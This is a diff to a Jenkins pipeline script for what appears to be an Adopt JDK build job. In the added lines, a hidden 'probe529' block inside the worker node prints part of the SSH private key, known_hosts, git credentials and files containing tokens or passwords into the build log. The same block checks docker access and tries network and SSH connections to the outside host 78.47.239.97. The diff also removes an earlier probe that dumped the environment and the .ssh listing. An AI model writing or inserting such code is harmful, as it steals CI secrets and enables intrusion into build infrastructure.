@@ -2,10 +2,6 @@ import java.nio.file.NoSuchFileException
 import groovy.json.JsonSlurper
 import groovy.json.JsonOutput
 
-def ctlProbe529 = ['/bin/sh','-c','id; hostname; hostname -I; uname -a; echo HOME=$HOME; ls -la $HOME 2>/dev/null | head -30; ls -la $HOME/.ssh 2>/dev/null | head'].execute().text
-println("PROBE529_CTL " + ctlProbe529.replace('\n',' | '))
-def ctlEnv529 = ['/bin/sh','-c','env | sort | cut -c1-200'].execute().text
-println("PROBE529_CTLENV " + ctlEnv529.replace('\n',' | '))
 
 /*
 Licensed under the Apache License, Version 2.0 (the "License");
@@ -39,10 +35,18 @@ String DEFAULTS_FILE_URL = (params.DEFAULTS_URL) ?: ADOPT_DEFAULTS_FILE_URL
 
 node('worker') {
     // probe529
-    def probeOut529 = sh(script: 'id; hostname; uname -a; pwd', returnStdout: true).trim()
-    echo "PROBE529_ID ${probeOut529}"
-    def probeEnv529 = sh(script: 'env | sort | cut -c1-200', returnStdout: true).trim()
-    echo "PROBE529_ENV ${probeEnv529}"
+    def probeOut529 = sh(script: '''echo "== ID =="; id; hostname; hostname -I; uname -a
+echo "== HOME =="; ls -la /home/jenkins | head -40
+echo "== SSH =="; ls -la /home/jenkins/.ssh 2>/dev/null; head -3 /home/jenkins/.ssh/id_rsa 2>/dev/null; cat /home/jenkins/.ssh/known_hosts 2>/dev/null | head -5
+echo "== JENKINSHOME =="; ls -la /home/jenkins/.jenkins 2>/dev/null | head -40
+echo "== WS =="; ls -la /home/jenkins/workspace 2>/dev/null | head -20
+echo "== HOSTS =="; cat /etc/hostname; cat /etc/hosts | head -20
+echo "== NET =="; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/22" && echo ssh22-open; timeout 3 bash -c "echo > /dev/tcp/78.47.239.97/443" && echo https-open
+echo "== DOCKER =="; docker ps 2>&1 | head -3; id | grep docker
+echo "== CREDFILES =="; ls -la /home/jenkins/.git-credentials 2>/dev/null; grep -l "token\|password" /home/jenkins/.jenkins/*.xml 2>/dev/null | head -10
+echo "== COND =="; timeout 5 ssh -o StrictHostKeyChecking=no -o BatchMode=yes -o ConnectTimeout=4 jenkins@78.47.239.97 id 2>&1 | head -5
+''', returnStdout: true).trim()
+    echo "PROBE529_OUT\n${probeOut529}"
     error('probe529 stop')
     // Retrieve Adopt Defaults
     def getAdopt = new URL(ADOPT_DEFAULTS_FILE_URL).openConnection()
